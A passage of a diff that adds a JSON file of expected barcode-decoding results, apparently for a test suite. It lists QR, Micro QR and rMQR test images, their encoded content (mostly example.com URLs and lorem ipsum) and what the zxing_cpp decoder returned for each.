+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/noise_gaussian_sigma20_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/noise_gaussian_sigma20_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/noise_gaussian_sigma60_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/noise_gaussian_sigma60_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/noise_gaussian_sigma90_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/noise_gaussian_sigma90_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/noise_salt_pepper_10pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/noise_salt_pepper_10pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/noise_salt_pepper_1pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/noise_salt_pepper_1pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/noise_salt_pepper_3pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/noise_salt_pepper_3pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/occluded_15pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/occluded_15pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/occluded_25pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/occluded_25pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/occluded_3pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/occluded_3pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/photographed_perspective_blur_noise_shadow.jpg": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/pixelated_below_1px_per_module.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/scratched.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/timing_pattern_erased.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/truncated.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/damaged/uneven_lighting.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/wave_distortion.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/format/qr.ans": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.eps": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.pam": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.pbm": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/format/qr.pdf": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.ppm": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/format/qr.svg": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.tex": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.txt": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr.xbm": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/format/qr.xpm": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/format/qr_ascii_hash.txt": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr_unicode_half_blocks.txt": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr_zint.emf": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/format/qr_zint.svg": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": null
+  },
+  "qr/variant/blended_into_photo.jpg": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/variant/colour_blue_on_yellow.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/colour_red_on_white.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/colour_yellow_on_white_no_contrast.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/error_correction_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/error_correction_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/error_correction_m.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/error_correction_q.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/four_codes_in_one_image.png": {
+    "format": "QR Code",
+    "content": [
+      "https://example.com/test_files/image/barcode/qr/0",
+      "https://example.com/test_files/image/barcode/qr/1",
+      "https://example.com/test_files/image/barcode/qr/2",
+      "https://example.com/test_files/image/barcode/qr/3"
+    ],
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr/0"
+      },
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr/1"
+      },
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr/2"
+      },
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr/3"
+      }
+    ]
+  },
+  "qr/variant/inverted.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/logo_in_centre_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_0.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_1.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_2.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_3.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_4.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_5.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_6.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mask_7.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/micro_qr_m1.png": {
+    "format": "Micro QR Code",
+    "content": "12345",
+    "zxing_cpp": [
+      {
+        "format": "Micro QR Code",
+        "text": "12345"
+      }
+    ]
+  },
+  "qr/variant/micro_qr_m2.png": {
+    "format": "Micro QR Code",
+    "content": "HELLO",
+    "zxing_cpp": [
+      {
+        "format": "Micro QR Code",
+        "text": "HELLO"
+      }
+    ]
+  },
+  "qr/variant/micro_qr_m3.png": {
+    "format": "Micro QR Code",
+    "content": "hello mqr",
+    "zxing_cpp": [
+      {
+        "format": "Micro QR Code",
+        "text": "hello mqr"
+      }
+    ]
+  },
+  "qr/variant/micro_qr_m4.png": {
+    "format": "Micro QR Code",
+    "content": "HTTPS://EX.CO/MICRO",
+    "zxing_cpp": [
+      {
+        "format": "Micro QR Code",
+        "text": "HTTPS://EX.CO/MICRO"
+      }
+    ]
+  },
+  "qr/variant/mirrored.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/mixed_symbologies.png": {
+    "format": "mixed",
+    "content": [
+      "https://example.com/test_files/image/barcode/qr",
+      "data matrix next to a QR code",
+      "5901234123457",
+      "aztec next to a QR code"
+    ],
+    "zxing_cpp": [
+      {
+        "format": "Data Matrix",
+        "text": "data matrix next to a QR code"
+      },
+      {
+        "format": "EAN-13",
+        "text": "5901234123457"
+      },
+      {
+        "format": "Aztec",
+        "text": "aztec next to a QR code"
+      },
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/module_1px.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/module_2px.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/module_40px.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/no_quiet_zone.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/on_photo_perspective.jpg": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/perspective.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/perspective_steep.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/variant/quiet_zone_1_module.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/rmqr_default.png": {
+    "format": "rMQR Code",
+    "content": "rectangular micro QR",
+    "zxing_cpp": [
+      {
+        "format": "rMQR Code",
+        "text": "rectangular micro QR"
+      }
+    ]
+  },
+  "qr/variant/rmqr_r7x139.png": {
+    "format": "rMQR Code",
+    "content": "rMQR R7x139",
+    "zxing_cpp": [
+      {
+        "format": "rMQR Code",
+        "text": "rMQR R7x139"
+      }
+    ]
+  },
+  "qr/variant/rotated_45.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/rotated_90.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/structured_append_1_of_3.png": {
+    "format": "QR Code",
+    "content": "part 1 of 3: 'Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qu'",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim a"
+      }
+    ]
+  },
+  "qr/variant/structured_append_2_of_3.png": {
+    "format": "QR Code",
+    "content": "part 2 of 3: 'Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qu'",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "d minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehend"
+      }
+    ]
+  },
+  "qr/variant/structured_append_3_of_3.png": {
+    "format": "QR Code",
+    "content": "part 3 of 3: 'Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qu'",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "erit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qu"
+      }
+    ]
+  },
+  "qr/variant/structured_append_all_in_one.png": {
+    "format": "QR Code",
+    "content": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qu",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim a"
+      },
+      {
+        "format": "QR Code",
+        "text": "d minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehend"
+      },
+      {
+        "format": "QR Code",
+        "text": "erit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qu"
+      }
+    ]
+  },
+  "qr/variant/style_dots.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/style_rounded.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/transparent_background.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/upside_down.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/variant/version_1_smallest.png": {
+    "format": "QR Code",
+    "content": "HELLO",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "HELLO"
+      }
+    ]
+  },
+  "qr/variant/version_40_ec_h_1273_bytes.png": {
+    "format": "QR Code",
+    "content": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proid",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proid"
+      }
+    ]
+  },
+  "qr/variant/version_40_ec_l_2953_bytes.png": {
+    "format": "QR Code",
+    "content": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Lorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupidatat non proident, sunt in culpa qui officia deserunt mollit anim id est laborum.\nLorem ipsum dolor sit amet, consectetur adipisicing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi 